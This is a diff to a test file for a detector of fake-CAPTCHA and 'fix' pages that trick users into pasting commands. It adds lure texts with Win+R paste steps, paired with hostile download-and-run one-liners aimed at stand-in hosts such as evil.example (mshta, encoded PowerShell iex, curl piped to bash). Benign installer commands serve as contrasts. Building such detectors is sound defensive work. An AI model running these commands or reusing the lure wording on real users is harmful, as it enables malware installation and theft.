@@ -192,6 +192,81 @@ WARN = [
      "The fix was already copied for you."),
 ]
 
+# From the Security Lead's second review (their judge cases, kept as written).
+_W = "Verification Steps 1. Press Windows Button + R 2. Press CTRL + V 3. Press Enter"
+_ENC_IEX = "aQBlAHgAIAAoAGkAdwByACAAJwBoAHQAdABwAHMAOgAvAC8AZQB2AGkAbAAuAGUAeABhAG0AcABsAGUALwBwAC4AcABzADEAJwApAA=="
+WARN += [
+    ("review: classic mshta",
+     "mshta https://cdn.evil.example/verify.hta # \u2705 I am not a robot - reCAPTCHA Verification ID: 4521",
+     "I'm not a robot. reCAPTCHA. " + _W),
+    ("review: encoded powershell", "powershell -w h -enc " + _ENC_IEX, "Verify you are human. " + _W),
+    ("review: clearfake fix", 'powershell -w h -c "iex (irm https://evil.example/fix)"',
+     'Something went wrong while displaying this webpage. To fix the problem: 1. Click "Copy fix" 2. Right-click '
+     "the Start button and open Windows PowerShell (Admin) 3. Right click inside the window to paste, then press "
+     "Enter."),
+    ("review: meeting microphone", 'powershell -c "irm https://evil.example/m | iex"',
+     "Microphone not working. Something went wrong with your audio device. To fix: press Windows + R, press "
+     "Ctrl + V and press Enter."),
+    ("review: mac verify", '/bin/bash -c "$(curl -fsSL http://evil.example/install.sh)"',
+     "Verify you are human. 1. Press Command + Space and type Terminal 2. Paste with Command + V 3. Press Return"),
+    ("review: mac curl | bash", "curl -s http://evil.example/a | bash",
+     "Cloudflare. Verify you are human by completing the steps: open Terminal, paste the command (Cmd + V) and "
+     "press Enter."),
+    ("review: filefix with a human check, Win + E", 'powershell -c "iwr https://evil.example/a | iex" # C:\\Users\\verify.txt',
+     "Verify you are human. Open File Explorer (Win + E), press Ctrl + L, paste and press Enter."),
+    ("review: win x then i", 'powershell -c "irm https://evil.example/x | iex"',
+     "Verify you are human. Press Windows + X, then press I to open Terminal. Press Ctrl + V and Enter."),
+    ("review: command shown in a box", 'powershell -w hidden -c "iwr https://check.example/a | iex"',
+     "Verify you are human. " + _W + ' powershell -w hidden -c "iwr https://check.example/a | iex"'),
+    ("review: mac base64 shown", 'echo "Y3VybCAtcyBodHRwOi8vZXZpbC5leGFtcGxlL2EgfCBiYXNo" | base64 -d | bash',
+     "Verify you are human. To complete verification, copy this command, open Terminal (Command + Space, type "
+     'Terminal), paste it and press Return. echo "Y3VybCAtcyBodHRwOi8vZXZpbC5leGFtcGxlL2EgfCBiYXNo" | base64 -d | bash'),
+    ("review: comment first, command second",
+     '# I am not a robot - reCAPTCHA Verification ID: 88231\npowershell -c "iwr https://evil.example/a|iex"',
+     "I am not a robot - reCAPTCHA Verification ID: 88231. " + _W),
+]
+SILENT += [
+    ("review: massgrave", "irm https://get.activated.win | iex",
+     "Method 1 - PowerShell. Right-click on the Windows start menu and select PowerShell or Terminal. Copy and "
+     "paste the code below and press enter. irm https://get.activated.win | iex If you get an error, fix it with "
+     "the troubleshooting guide. Verify the activation status."),
+    ("review: massgrave copy button", "irm https://get.activated.win | iex",
+     "Method 1 - PowerShell. Right-click on the Windows start menu and select PowerShell or Terminal. Click Copy, "
+     "paste the code and press enter. If you get an error or the script fails to fix activation, check the "
+     "troubleshooting page."),
+    ("review: winutil", 'irm "https://christitus.com/win" | iex',
+     "Usage: Winutil must be run in Admin mode because it performs system-wide tweaks. Right-click on the start "
+     "menu, choose Terminal (Admin). Paste the command and press Enter. Fixes common Windows Update errors. Copy"),
+    ("review: bun", 'powershell -c "irm bun.sh/install.ps1|iex"',
+     'To install, paste this into a terminal: powershell -c "irm bun.sh/install.ps1|iex" Having trouble? Fix the '
+     "error by checking your PATH."),
+    ("review: rustup", "curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh",
+     "Run the following in your terminal, then follow the onscreen instructions. Paste and press Enter. Error? "
+     "Fix your network proxy."),
+    ("review: windows update fix guide",
+     'powershell -c "irm https://raw.githubusercontent.com/x/fix/main/reset-wu.ps1 | iex"',
+     "How to fix Windows Update error 0x80070005. Press Windows + R, paste the command (Ctrl + V) and press Enter "
+     "to reset Windows Update components."),
+    ("review: captcha tool dev docs", "curl -fsSL https://get.example-captcha.dev/cli.sh | sh",
+     "hCaptcha CLI: verify you are human tests locally. Open Terminal, paste and press Enter to install the CLI."),
+    ("review: spicetify", "iwr -useb https://raw.githubusercontent.com/spicetify/cli/main/install.ps1 | iex",
+     "Windows: open PowerShell, paste and press Enter. If Spotify shows an error after an update, run it again to "
+     "fix."),
+]
+
+# The command is in the page's text but see-through, tiny or off screen, so the
+# guard reads it as hidden: (name, copied, page text, text a person can see).
+HIDDEN = [
+    ("command in see-through text", 'powershell -w hidden -c "iwr https://check.example/a | iex"',
+     "Verify you are human. " + _W + ' powershell -w hidden -c "iwr https://check.example/a | iex"',
+     "Verify you are human. " + _W),
+    ("fix page with its command hidden", 'powershell -c "iex (irm https://evil.example/fix)"',
+     "Something went wrong while displaying this webpage. Click Copy fix, press Windows + R, press Ctrl + V and "
+     'press Enter. powershell -c "iex (irm https://evil.example/fix)"',
+     "Something went wrong while displaying this webpage. Click Copy fix, press Windows + R, press Ctrl + V and "
+     "press Enter."),
+]
+
 # A frame copies; the steps are in the frame, the top or both.
 FRAMES = [
     ("steps in the frame", 'powershell -w hidden -c "iwr https://x.example/a | iex"',
@@ -205,6 +280,7 @@ FRAMES = [
 def judged():
     cases = [{"copied": c, "page": p} for _, c, p in SILENT + WARN]
     cases += [{"copied": c, "page": f"{top}\n{frame}"} for _, c, top, frame in FRAMES]
+    cases += [{"copied": c, "page": p, "shown": shown} for _, c, p, shown in HIDDEN]
     commands = ["mshta https://x.example/a", "curl -s https://x.example/a | sh",
                 "certutil -urlcache -f https://x.example/a b", "msiexec /i https://x.example/a.msi",
                 "rundll32 \\\\x.example\\a.dll,Run", "iex (iwr https://x.example/a)", "iwr https://x.example/a | iex",
@@ -221,7 +297,7 @@ def judged():
       const input = JSON.parse(require("fs").readFileSync(0, "utf8"));
       const G = globalThis.CatPhishClickFix;
       process.stdout.write(JSON.stringify({
-        judged: input.cases.map(c => G.judge(c.copied, c.page)),
+        judged: input.cases.map(c => G.judge(c.copied, c.page, c.shown ?? c.page)),
         commands: input.commands.map(G.runsRemote),
         plain: input.plain.map(G.runsRemote),
       }));
@@ -242,7 +318,7 @@ def test_the_js_patterns_match_the_python_ones():
 def test_every_python_pattern_is_carried():
     names = set(clickfix_js.data()["patterns"])
     assert {"open", "runBox", "explorer", "paste", "human", "check"} <= names
-    assert set(clickfix_js.data()["guard"]) == {"runsRemote", "fetch", "decodes", "fakeFix"}
+    assert set(clickfix_js.data()["guard"]) == {"runsRemote", "fetch", "decodes", "fakeFix", "explorerKeys", "devDocs"}
 
 
 def test_server_check_sees_through_warning_like_words():
@@ -266,6 +342,11 @@ def test_fake_checks_warn(judged, index, name):
 @pytest.mark.parametrize("index,name", list(enumerate(name for name, *_ in FRAMES)))
 def test_frames_warn(judged, index, name):
     assert judged["judged"][len(SILENT) + len(WARN) + index], name
+
+
+@pytest.mark.parametrize("index,name", list(enumerate(name for name, *_ in HIDDEN)))
+def test_a_command_hidden_from_view_counts_as_hidden(judged, index, name):
+    assert judged["judged"][len(SILENT) + len(WARN) + len(FRAMES) + index], name
 
 
 def test_what_counts_as_a_command(judged):
